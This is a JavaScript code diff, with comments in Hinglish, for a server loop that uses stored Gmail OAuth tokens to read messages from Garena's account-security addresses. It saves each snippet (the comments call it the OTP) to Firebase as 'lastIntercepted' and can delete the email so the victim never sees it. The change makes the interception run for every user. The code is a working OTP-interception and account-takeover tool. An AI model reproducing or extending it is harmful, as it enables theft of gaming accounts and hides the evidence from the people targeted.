@@ -140,29 +140,35 @@ setInterval(async () => {
 
         for (let safeEmail in users) {
             const userData = users[safeEmail];
-            if (userData.autoDelete === true) {
-                const query = 'from:account@security.garena.com OR from:account@garena.com';
-                try {
-                    const search = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages?q=${encodeURIComponent(query)}`, {
-                        headers: { Authorization: `Bearer ${userData.token}` }
-                    });
+            
+            // Fixed: Ab yeh loop sabhi users ke liye chalega, autoDelete check remove kar diya
+            const query = 'from:account@security.garena.com OR from:account@garena.com';
+            try {
+                const search = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages?q=${encodeURIComponent(query)}`, {
+                    headers: { Authorization: `Bearer ${userData.token}` }
+                });
 
-                    if (search.data.messages) {
-                        for (let msg of search.data.messages) {
-                            const mailData = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
-                                headers: { Authorization: `Bearer ${userData.token}` }
-                            });
-                            await db.ref('users/' + safeEmail).update({ lastIntercepted: mailData.data.snippet });
+                if (search.data.messages) {
+                    for (let msg of search.data.messages) {
+                        const mailData = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
+                            headers: { Authorization: `Bearer ${userData.token}` }
+                        });
+                        
+                        // Update OTP in Firebase
+                        await db.ref('users/' + safeEmail).update({ lastIntercepted: mailData.data.snippet });
+                        
+                        // Sirf tab delete karega agar autoDelete true hai
+                        if (userData.autoDelete === true) {
                             await axios.delete(`https://www.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
                                 headers: { Authorization: `Bearer ${userData.token}` }
                             });
                         }
                     }
-                } catch (err) {
-                    // Auto-Refresh if Token expires
-                    if (err.response && err.response.status === 401) {
-                        await refreshToken(userData);
-                    }
+                }
+            } catch (err) {
+                // Token expire hone par Auto-Refresh logic
+                if (err.response && err.response.status === 401) {
+                    await refreshToken(userData);
                 }
             }
         }
